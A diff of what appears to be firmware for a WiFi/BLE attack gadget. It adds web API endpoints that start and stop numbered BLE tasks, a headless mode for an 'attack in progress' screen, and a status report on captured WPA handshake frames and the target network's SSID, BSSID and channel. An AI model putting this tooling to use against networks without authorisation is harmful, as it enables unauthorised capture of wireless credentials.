+  } else if (method == "POST" && path == "/api/ble/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      String kindStr = getFormParam(request, "kind");
+      int k = kindStr.toInt();
+      if (!(k == 0 || (k >= 1 && k <= 7) || (k >= 100 && k <= 110))) {
+        sendJsonResponse(client, "{\"ok\":false,\"error\":\"bad_kind\"}", 400);
+      } else {
+        g_pendingBleKind = k;
+        g_taskStop = false;
+        g_pendingWebTask = WTASK_BLE;
+        sendJsonResponse(client, "{\"ok\":true,\"kind\":" + String(k) + "}");
+      }
+    }
+  } else if (method == "POST" && path == "/api/ble/stop") {
+    g_taskStop = true;
+    sendJsonResponse(client, "{\"ok\":true}");
   } else if (method == "POST" && path == "/handshake/scan") {
     // Graceful scan: stop AP services, perform scan, restart AP, results kept
     // 防抖：仅当未在扫描中时才进行
@@ -8508,6 +9459,7 @@ void completeHandshakeLED() {
 
 // 显示攻击状态页面，包含居中的"源攻击中"文字和闪烁的WiFi图标
 void showAttackStatusPage(const char* attackType) {
+  if (!g_displayReady) return; // 无屏模式跳过绘制
   static unsigned long lastBlinkTime = 0;
   static bool wifiVisible = true;
   static int blinkCount = 0;
@@ -9453,12 +10405,20 @@ void sendPcapDownload(WiFiClient& client) {
 
 // 发送抓包状态API
 void sendCaptureStatus(WiFiClient& client) {
+  bool capCompleted = quick_capture_completed || handshakeDataAvailable || isHandshakeCaptured;
+  unsigned long capTime = 0;
+  if (quick_capture_completed && quick_capture_end_time >= quick_capture_start_time) {
+    capTime = (quick_capture_end_time - quick_capture_start_time) / 1000;
+  } else if (g_quickCaptureStartMs > 0) {
+    capTime = (millis() - g_quickCaptureStartMs) / 1000;
+  }
   String json = "{";
-  json += "\"completed\":" + String(quick_capture_completed ? "true" : "false") + ",";
+  json += "\"running\":" + String(hs_sniffer_running ? "true" : "false") + ",";
+  json += "\"completed\":" + String(capCompleted ? "true" : "false") + ",";
   json += "\"handshake_frames\":" + String(capturedHandshake.frameCount) + ",";
   json += "\"management_frames\":" + String(capturedManagement.frameCount) + ",";
-  json += "\"capture_time\":" + String((quick_capture_end_time - quick_capture_start_time) / 1000) + ",";
-  json += "\"file_size\":" + String(globalPcapData.size()) + ",";
+  json += "\"capture_time\":" + String(capTime) + ",";
+  json += "\"file_size\":" + String((unsigned long)globalPcapData.size()) + ",";
   json += "\"target_ssid\":\"" + _selectedNetwork.ssid + "\",";
   json += "\"target_bssid\":\"" + macToString(_selectedNetwork.bssid, 6) + "\",";
   json += "\"target_channel\":" + String(_selectedNetwork.ch) + ",";
@@ -9544,9 +10504,3 @@ void displayWebServiceStatus() {
 // 独立成文件，避免与主目录 WiFi 代码耦合
 #include "ble_features.h"
 #include "clock_feature.h"
-#include "fluid_demo.h"
-
-void homeActionFluidDemo() {
-  stabilizeButtonState();
-  runFluidDemo();
-}
